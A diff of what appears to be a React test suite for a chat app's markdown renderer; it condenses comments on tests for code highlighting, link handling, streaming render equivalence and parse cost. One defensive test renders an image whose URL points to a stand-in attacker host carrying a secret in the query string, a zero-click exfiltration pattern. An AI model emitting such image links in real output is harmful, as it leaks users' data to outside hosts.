@@ -22,11 +22,8 @@ vi.mock('react-markdown', async (importOriginal) => {
     },
   };
 });
-// Every character the streaming splitter (markdown-blocks.ts) hands to the
-// markdown parser, so the cost pins below see ALL the work an update does, not
-// just the react-markdown passes. Only the app's own import of remark-parse is
-// wrapped (react-markdown's copy is loaded outside the mock), so this counts the
-// splitter alone; it passes through unchanged.
+// Counts the characters the streaming splitter (markdown-blocks.ts) hands to remark-parse, so the cost
+// pins see all the work of an update. react-markdown's own copy loads outside this mock.
 const splitterParsed = vi.hoisted(() => ({ chars: 0 }));
 vi.mock('remark-parse', async (importOriginal) => {
   const actual = await importOriginal<typeof import('remark-parse')>();
@@ -56,15 +53,9 @@ vi.mock('./tool-views/ChatsearchRefBlock', () => ({
 
 afterEach(cleanup);
 
-// The regression this pins: the Copy button used to be derived from
-// `child.props.children` and only accepted a STRING. rehype-highlight replaces
-// the code element's text node with a <span> tree as soon as highlight.js
-// recognises ANY token, so the button silently disappeared on exactly the
-// blocks worth copying — and survived only on blocks the highlighter failed to
-// tokenise. The failure is invisible (a missing button looks like a design
-// choice), and `bash` flips between the two states depending on whether the
-// snippet happens to contain a comment, so a single sample proves nothing.
-// Every variant below must behave identically.
+// rehype-highlight turns a code element's text into a <span> tree once any token is recognised, so a
+// Copy button derived from a string child disappears on exactly the highlighted blocks. One sample
+// proves nothing; every variant must behave identically.
 const FENCES: { name: string; md: string; code: string }[] = [
   {
     name: 'no language (highlighter emits no tokens)',
@@ -95,7 +86,7 @@ const FENCES: { name: string; md: string; code: string }[] = [
 ];
 
 describe('syntax highlighter', () => {
-  // perf-lab 2026-10-04: a fresh highlighter per render was ~1.8 s of a 34 s reply stream.
+  // A fresh highlighter per render is very slow while a reply streams.
   it('is built once, not once per render', () => {
     const before = highlighterBuilds.n;
     for (let i = 0; i < 5; i++) {
@@ -137,9 +128,7 @@ describe('MarkdownContent fenced code blocks', () => {
       const { container } = render(<MarkdownContent content={f.md} />);
       const code = container.querySelector('pre code');
       expect(code).not.toBeNull();
-      // text-code is the INLINE styling. A fenced block must never carry it —
-      // an unlanguaged fence used to, because "no className" was read as
-      // "inline" and an unlanguaged fence gets no class from the highlighter.
+      // text-code is the INLINE styling; a fenced block (even with no language, so no class) must not carry it.
       expect(code!.className).not.toContain('text-code');
     });
 
@@ -238,12 +227,7 @@ describe('MarkdownContent HTML disclosures', () => {
   });
 });
 
-// ---------------------------------------------------------------------------
-// Clickable URLs and file paths.
-// The regression this pins: a URL inside backticks (`http://127.0.0.1:8931/`)
-// rendered as dead text. remark-gfm only autolinks BARE urls in prose, so
-// anything Claude wrapped in code — inline or fenced — could not be clicked.
-// ---------------------------------------------------------------------------
+// remark-gfm autolinks only bare URLs in prose, so URLs and paths inside code need their own handling.
 describe('MarkdownContent links', () => {
   const hrefs = (c: HTMLElement) =>
     Array.from(c.querySelectorAll('a')).map((a) => a.getAttribute('href'));
@@ -370,8 +354,7 @@ describe('MarkdownContent file paths', () => {
   });
 
   it('makes media, archive and script paths clickable, not just readable documents', () => {
-    // Before 2026-09-05 only a short list of viewable types pilled, so a path
-    // to an .mp3 or a .zip could not be clicked at all.
+    // Paths to non-viewable types pill too.
     for (const [md, label] of [
       ['play /home/d/song.mp3', 'song.mp3'],
       ['watch /home/d/clip.mp4', 'clip.mp4'],
@@ -407,10 +390,8 @@ describe('MarkdownContent file paths', () => {
   });
 });
 
-// 2026-09-10 security review (Destin's "tap to show"): a picture from a WEBSITE
-// must not load until the person taps Show — its address can carry stolen text,
-// so an auto-loaded remote image is a zero-click exfiltration channel. A data:
-// image has no network fetch and renders immediately.
+// A website picture must not load until tapped: its address can carry stolen text, so auto-loading is a
+// zero-click exfiltration channel. A data: image has no fetch and renders at once.
 describe('remote images wait for a tap; local images render inline', () => {
   it('a website image renders a Show button, not an <img>, until tapped', () => {
     render(<MarkdownContent content={'![cat](https://attacker.example/p.png?d=SECRET)'} />);
@@ -444,10 +425,8 @@ describe('remote images wait for a tap; local images render inline', () => {
   });
 });
 
-// Streaming (smoothness sweep A5): a growing reply is drawn piece by piece, and
-// the page must be byte-for-byte what drawing the whole text at once gives.
-// Pure CPU work (every prefix drawn twice and compared): budgeted in CPU time, not wall time —
-// tests/helpers/cpu-budget.ts says why (a starved verify run took 30 s+ for a 1 s test).
+// A growing reply is drawn piece by piece and must match drawing the whole text at once.
+// Pure CPU work, so budgeted in CPU time (tests/helpers/cpu-budget.ts).
 describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_LIMIT_MS }, () => {
   budgetCpuPerTest();
   // `live` = the reply is still streaming (only then may a long open fence be drawn in chunks).
@@ -457,26 +436,16 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
       <MarkdownContent content={md} sessionId="s1" incremental={incremental} live={live} />
     </SessionRefsEnabled.Provider>
   );
-  // The page as markup with each element's attributes in name order. WHY sorted:
-  // React appends an attribute it adds to an EXISTING element (a code block's
-  // `class` arriving once its language is typed) after the ones already there,
-  // so an element updated in place lists them in a different order than a fresh
-  // one. Order carries no meaning to the browser, and today's whole-message
-  // render updates in place too; everything else — text nodes included — is
-  // compared exactly.
-  // WHY adjacent text nodes are joined (without touching the page): a long open code
-  // fence is drawn in chunks, so one run of plain text can arrive as two text nodes
-  // where the whole-message render has one. The browser shows them identically.
+  // The page as markup, attributes sorted: React appends an attribute added to an existing element, so order
+  // differs from a fresh render and means nothing. Adjacent text nodes are joined: a long open fence is drawn
+  // in chunks, which the browser shows identically. Everything else is compared exactly.
   const canonical = (root: Element): string => {
     const parts: string[] = [];
     let text = '';
     const flush = () => { if (text) parts.push(JSON.stringify(text)); text = ''; };
-    // A frozen chunk of a still-open fence sits in a plain wrapper span (CSS containment only);
-    // it is looked through, since it adds no text and no visible structure.
-    // WHY one append buffer: the CPU profile showed serializer/GC work in this
-    // test. Avoid per-element recursive strings and lazy DOMTokenList/NamedNodeMap
-    // objects, while still visiting every node/attribute at every checkpoint.
-    // DOM class tokens split on ASCII whitespace only, not all Unicode whitespace.
+    // A frozen chunk of an open fence sits in a wrapper span (CSS containment only), so it is looked through.
+    // One append buffer keeps this cheap: per-element strings and lazy DOM collections cost too much CPU.
+    // DOM class tokens split on ASCII whitespace only.
     const chunkClass = /(?:^|[ \t\n\f\r])yc-fence-chunk(?:[ \t\n\f\r]|$)/;
     const attribute = (el: Element, name: string) => `${name}=${JSON.stringify(el.getAttribute(name))}`;
     const visit = (parent: Node) => {
@@ -615,8 +584,7 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
     live.unmount();
   });
 
-  // Review F2: a raw-HTML block near the top (a comment, a <br>) used to hold
-  // everything below it live, so every word re-parsed the whole reply twice.
+  // Raw HTML near the top must not keep everything below it live.
   it('re-draws only the unfinished paragraph when raw HTML sits near the top', () => {
     const body = '<!-- note -->\n\nTop <br> line\n\n<br>\n\n' + MARKDOWN_STREAM_CORPUS.find((s) => s.name === 'long mixed reply')!.md.repeat(2);
     const live = render(<Bubble md="<!--" incremental />);
@@ -684,10 +652,8 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
   });
 
 
-  // Review F4: seeded random replies, streamed word by word into a bubble that
-  // sometimes mounts mid-reply, compared as DRAWN PAGES (not parse trees) with
-  // the whole-message render after every word. Mixes in the constructs that act
-  // across blocks: disclosures, raw HTML, link definitions, footnotes, pictures.
+  // Seeded random replies, streamed word by word into a bubble that may mount mid-reply, compared as drawn
+  // pages with the whole-message render. The fragments include constructs that act across blocks.
   it('draws random replies exactly like the whole message after every word, keeping the same elements', () => {
     const FRAGS = ['Para with *em* and `code`.', 'Another line', '# Head', 'Setext', '===', '---', '- item', '  - nested', '1. one',
       '> quote', '```js', 'let x = 1;', '```', '    indented', '| a | b |', '| - | - |', '| 1 | 2 |', '<details>', '<summary>Sum</summary>',
@@ -718,9 +684,8 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
         live.rerender(<Bubble md={p} incremental />);
         today.rerender(<Bubble md={p} />);
         expect(canonical(live.container), `doc ${docs}, after ${JSON.stringify(p)}`).toBe(canonical(today.container));
-        // Every element today's render kept through this update, the streamed
-        // render kept too (review F1). A footnote arriving is the one documented
-        // exception: it switches to the whole-message render once.
+        // Every element the whole-message render kept, the streamed one keeps too. The one exception: a footnote
+        // arriving switches to the whole-message render once.
         const nextLive = elementsByPath(live.container);
         const nextToday = elementsByPath(today.container);
         if (!p.includes('[^1]:')) {
@@ -736,12 +701,8 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
     }
   });
 
-  // What each streamed update costs, in characters: everything the splitter
-  // parsed plus everything handed to react-markdown. Today's whole-message
-  // render hands react-markdown the whole message once per update — and a
-  // react-markdown pass parses AND transforms, highlights and reconciles, so
-  // counting a splitter parse as a full pass over the same text overstates our
-  // side. Counts, not clock time: the suite runs under load.
+  // Cost of each streamed update in characters: what the splitter parsed plus what react-markdown got.
+  // A splitter parse counted as a full pass overstates our side. Counts, not clock time.
   const streamCosts = (mountAt: string, base: string, deltas: string[]) => {
     const live = render(<Bubble md={mountAt} incremental />);
     let md = base;
@@ -798,11 +759,8 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
     expectNoMoreThanToday(costs);
   });
 
-  // The perf-lab "D7" class (2026-10-04): one long code fence redrew from its first
-  // line on every word, so per-word cost grew with the fence and the thread sat at
-  // 100%. Pinned by COUNTING the characters handed to the parser/colourer per word
-  // (not milliseconds): once the fence is long, a word must cost the same whether
-  // the fence is 200 lines or 800.
+  // One long code fence must not redraw from its first line on every word. Pinned by counting characters:
+  // a word costs the same whether the fence is 200 lines or 800.
   describe('one very long code fence that is still being typed', () => {
     const codeLine = (i: number) => `  const value${i} = compute(${i}, "row-${i}") ?? fallback[${i % 7}]; // step ${i}`;
     const fenceMd = (n: number) => `Here is the file:\n\n\`\`\`ts\nexport function generated() {\n${lines(n, codeLine)}\n`;
@@ -868,8 +826,7 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
       live.unmount();
     });
 
-    // Review 2026-10-04 item 1: the head used to be wrapped in a Provider only once it existed,
-    // so crossing 40 lines (and closing) changed the root element type and rebuilt the block.
+    // Crossing 40 lines, and closing, must not change the root element type (that rebuilds the block).
     it('keeps the SAME code block from under 40 lines, across the threshold, and across close', () => {
       // Mounted on its first words and grown, as a reply is: text drawn at mount stays one group.
       const live = render(<Bubble md="Here" incremental />);
@@ -963,13 +920,8 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
 
     // Review item 4: shapes that must stay correct (some fall back to the whole block).
     describe('other fence shapes', () => {
-      // WHY 50 lines, not 70: past 40 lines (two frozen 20-line chunks plus a live tail) is
-      // all these shapes need to cross, but every word is drawn by the real highlighter and
-      // the cost grows with the square of the fence. Measured CPU (this file, alone, ~4 s of
-      // it start-up): 70 lines took 5.5-6 s for most shapes and ~14 s for the 4-backtick one
-      // (which falls back to redrawing the whole block each word AND carried the code twice),
-      // and a loaded full run pushed that one past the 30 s limit. `after` is the short
-      // text following the inner ``` line, then the real ```` closer and a closing word.
+      // 50 lines is enough to cross two frozen 20-line chunks plus a tail; every word is highlighted, so cost
+      // grows with the square of the fence and longer ones time out under load. `after` follows the inner ```.
       const code = lines(50, (i) => `  call(${i}); // line ${i}`);
       const after = lines(8, (i) => `  after(${i}); // line ${i}`);
       for (const [name, md] of [
@@ -1004,23 +956,13 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
       });
     });
 
-    // A bubble that MOUNTS part-way through a reply (switching back to the chat, a torn-off window,
-    // a chat that was hidden while the reply began) draws what it was given as one group, with text
-    // before the fence in it. The rest of the reply must still be cheap per word, keep the same
-    // code block, and draw as one piece when the turn ends.
+    // A bubble that mounts mid-reply (chat switch, torn-off window) draws what it was given as one group. The
+    // rest must stay cheap per word, keep the same code block, and draw as one piece at the end.
     describe('a bubble that mounts in the middle of an open fence', () => {
       const row = (i: number) => (i % 10 === 9 ? '' : `  const value${i} = compute(${i}); // step ${i}`);
       const mount = (n: number) => `Intro paragraph.\n\n- a list before it\n\n\`\`\`ts\n${lines(n, row)}\n`;
-      // WHY word-sized steps only in two windows, a line per step between them: these tests used to
-      // stream all 120 lines word by word — 1,405 full rerenders, ~15 s of CPU alone for the first,
-      // five times the heaviest test `budgetCpuPerTest` was sized for — and a loaded `verify.sh
-      // --full` (load 135) pushed it to 35 s and over the budget with nothing regressed. Per-step cost
-      // was measured flat across the run (it is the bounded tail, not the fence), so the volume
-      // measured nothing. What they guard is that a word costs the same once the fence is 100 lines
-      // longer: so words stream through WINDOW lines just after the mount (fence ~100 lines) and
-      // through the same WINDOW lines GROW lines later (fence ~200), both at the same place in the
-      // 20-line chunk cycle so their costs are comparable; the lines between arrive whole, still
-      // counted and bounded.
+      // Words stream only through two WINDOW-line stretches (fence ~100 and ~200 lines, same place in the 20-line
+      // chunk cycle so costs compare); lines between arrive whole. Streaming every word blows the CPU budget.
       const WINDOW = 10;
       const GROW = 100;
       const windowed = (line: (i: number) => string) => {
@@ -1029,10 +971,8 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
         const late = tokenDeltas(lines(WINDOW, (i) => line(GROW + i)) + '\n');
         return { deltas: [...early, ...middle, ...late], lateFrom: early.length + middle.length, earlyTo: early.length };
       };
-      // WHY a same-run comparison of COUNTED work (characters parsed + drawn), never CPU time: it
-      // does not move with machine load. A word typed GROW lines further into the fence costs what
-      // one typed just after the mount did; per-word work that grew with the fence (100 → 200 lines)
-      // would roughly double it. costs[0] is skipped: the first update may split the message once.
+      // Compares counted work within one run, so machine load cannot move it: per-word cost that grew with the
+      // fence would roughly double. costs[0] is skipped: the first update may split the message once.
       const expectSameCostLater = (costs: number[], w: { lateFrom: number; earlyTo: number }) => {
         expect(GROW % OPEN_FENCE_CHUNK_LINES, 'windows must sit at the same chunk phase').toBe(0);
         const earlyMax = Math.max(...costs.slice(1, w.earlyTo));
@@ -1124,9 +1064,8 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
       });
     });
 
-    // perf-lab 2026-10-04: without containment, layout of the newest line re-ran over the whole
-    // block (70 -> 520 ms per 2 s on 500 lines). It must NOT be paint containment: that clips
-    // sideways and a long code line would stop scrolling the <pre>.
+    // Frozen chunks need containment or layout re-runs over the whole block. Not paint containment: that
+    // clips sideways and a long code line would stop scrolling the <pre>.
     it('wraps each frozen chunk in a layout-contained block that does not clip', async () => {
       const { readFileSync } = await import('node:fs');
       const css = readFileSync(`${process.cwd()}/src/renderer/styles/globals.css`, 'utf8');
@@ -1191,12 +1130,8 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
     });
   });
 
-  // Switching back to a session mid-reply mounts the bubble on a long prefix
-  // drawn as one document. That document is re-drawn as today until its last
-  // block is finished, and never parsed again on top of that.
-  // The promise has ONE accepted exception, pinned here: the update that first
-  // splits a message opened mid-reply parses it once (no redraw), so that update
-  // alone can cost a parse of the message plus the new block.
+  // A bubble mounted on a long prefix draws it as one document until its last block finishes. One accepted
+  // exception: the update that first splits it may parse the whole message plus the new block once.
   it('never does more work per word than the whole message after opening mid-reply, bar one split that redraws nothing', () => {
     const long = MARKDOWN_STREAM_CORPUS.find((s) => s.name === 'long mixed reply')!.md;
     const base = `${long}\n\n${long}\n\nA paragraph still being`;
@@ -1218,11 +1153,8 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
     expect(markdownRenders).toEqual([md]);
   });
 
-  // Review F1: content already on screen must never be replaced by a fresh copy
-  // as the reply grows — a replaced element loses what the person did to it (a
-  // tapped-to-load picture goes back to its placeholder, an opened disclosure
-  // snaps shut, a selection vanishes). These hold element identity across
-  // updates, not just the markup.
+  // Content on screen must keep its elements as the reply grows: a replaced one loses a tapped-to-load
+  // picture, an opened disclosure or a selection.
   const tapImage = (root: HTMLElement) => {
     fireEvent.click(screen.getByRole('button', { name: /image from/i }));
     const img = root.querySelector('img');
@@ -1372,12 +1304,8 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
     });
   }
 
-  // Real streams cut text anywhere — "\n\n2" in one update and ". x" in the
-  // next — while tokenDeltas keeps "\n\n2." together. This streams seeded
-  // random documents in random 1-7 character chunks, and cuts exactly where a
-  // markdown reading can flip: between a digit and "." or ")", between a
-  // label's "]" and ":", around "<" and around a blank line. After every update
-  // the page and every element today's render kept must match.
+  // Real streams cut text anywhere, so cut seeded documents into 1-7 character chunks, especially where a
+  // markdown reading can flip (digit and "."/")", "]" and ":", "<", blank lines).
   it('draws documents cut into random pieces exactly like the whole message, keeping the same elements', () => {
     const FRAGS = ['1. one', '2. two', '1) one', '2) two', '10. ten', '1', '2', '- a', '* b', '+ c', '-', '  cont', '[a]: /u', '[A]: /v "t"',
       'x [a] y', 'see [c] and [a][]', '[c]: /c',
@@ -1398,11 +1326,8 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
     };
     let seed = 20260925;
     const rnd = () => (seed = (seed * 1103515245 + 12345) % 2147483648) / 2147483648;
-    // A fixed count sized to ~5 s here, not a time box (under load a time box
-    // would quietly test less). WHY 70, not 200 (2026-09-29): the awkward-cut
-    // fragments added since made 200 documents take ~15 s alone and ~46 s in
-    // the full parallel suite, past the 30 s limit — a flake. 70 is back at
-    // ~5 s; the seed is fixed, so the same 70 documents run every time.
+    // A fixed count, not a time box (which would quietly test less under load). 70 documents runs ~5 s;
+    // many more exceed the 30 s limit in a parallel run. The seed is fixed.
     for (let docs = 0; docs < 70; docs++) {
       const md = Array.from({ length: 2 + Math.floor(rnd() * 5) }, () => FRAGS[Math.floor(rnd() * FRAGS.length)]).join(rnd() < 0.35 ? '\n' : '\n\n');
       const cuts = boundaries(md);
@@ -1427,13 +1352,8 @@ describe('MarkdownContent while a reply streams in', { timeout: CPU_BOUND_WALL_L
         expect(canonical(live.container), `doc ${JSON.stringify(md)}, after ${JSON.stringify(p)}`).toBe(canonical(today.container));
         const nextLive = elementsByPath(live.container);
         const nextToday = elementsByPath(today.container);
-        // The one accepted rebuild (markdown-blocks.ts, advanceStream): a
-        // single update that finishes the last block's unfinished line — so the
-        // block can change kind ("--" -> "---", "<b" -> "<br>", "[a]: " -> a
-        // definition) — AND starts a new block after a blank line. Today's
-        // render reuses the old element for whatever now sits in its place;
-        // ours draws both afresh. Nothing the person did is lost: that block
-        // was still being typed.
+        // The one accepted rebuild (markdown-blocks.ts, advanceStream): one update that finishes the last block's
+        // unfinished line (which can change its kind) AND starts a new block. That block was still being typed.
         const turned = !/[\r\n]$/.test(before) && /\n[ \t]*\n/.test(p.slice(before.length));
         if (!turned) {
           for (const [path, el] of nextToday) {
